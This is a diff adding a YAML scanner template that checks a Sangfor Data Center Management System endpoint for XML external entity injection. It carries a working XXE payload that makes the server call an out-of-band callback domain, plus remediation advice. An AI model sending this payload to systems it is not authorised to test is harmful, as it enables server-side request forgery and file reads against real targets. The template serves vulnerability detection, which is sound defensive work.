@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0506
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /src/sangforindex
+    Headers: 'Content-Type: text/xml'
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8" ?><!DOCTYPE root [
+      <!ENTITY rootas SYSTEM "http://$oobDomain/">
+      ]>
+      <xxx>
+      &rootas;
+      </xxx>
+    AdditionalParams: ""
+    Remark: 提交携带反连域名的 XML 实体，验证 XXE 是否解析外部实体（OOB 回连判定）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "8.2"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - ssrf
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服数据中心管理系统 XML 实体注入（XXE）
+    Description: |-
+      深信服数据中心管理系统的 /src/sangforindex 接口解析用户提交的 XML 且未禁用外部实体：
+      DOCTYPE 中声明 SYSTEM 实体即可让服务端向任意 URL 发起请求（SSRF/文件读取/内网探测）。
+      （**反连 OOB 判定**）：实体指向 $oobDomain 反连域名，服务端解析实体即产生回连，
+      反连平台按 token 命中即判定（内网拿不到回连时由延时规则兜底的写法见规范第 8.8 节，本模版仅 OOB）。
+      已知边界：目标无法出网（无 DNS/HTTP 出口）时漏报；反连平台未配置时 $oobDomain 渲染为空，
+      实体为空串不会命中（安全侧失败）。
+    Solution: 升级到官方修复版本；XML 解析禁用外部实体（setFeature disallow-doctype-decl）；限制服务器出网行为。
+    AffectedProducts: 深信服数据中心管理系统
+  en:
+    Name: Sangfor Data Center Management XML External Entity Injection (OOB)
+    Description: |-
+      The /src/sangforindex endpoint of the Sangfor Data Center management system parses
+      user-supplied XML with external entities enabled: a SYSTEM entity in the DOCTYPE makes the server request
+      any URL (SSRF/file read/internal probing).
+      Judgment basis (**OOB judgment**): the entity points at the $oobDomain callback domain — server-side
+      parsing produces a callback and the OOB platform matches by token (for an intranet time-based fallback
+      see spec 8.8; this template uses OOB only).
+      Known limitations: targets without outbound DNS/HTTP miss; with no OOB platform configured $oobDomain
+      renders empty and the entity is empty (fails safely).
+    Solution: Upgrade to the official fixed version; disable external entities in XML parsing (disallow-doctype-decl); restrict server egress.
+    AffectedProducts: Sangfor Data Center Management System
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
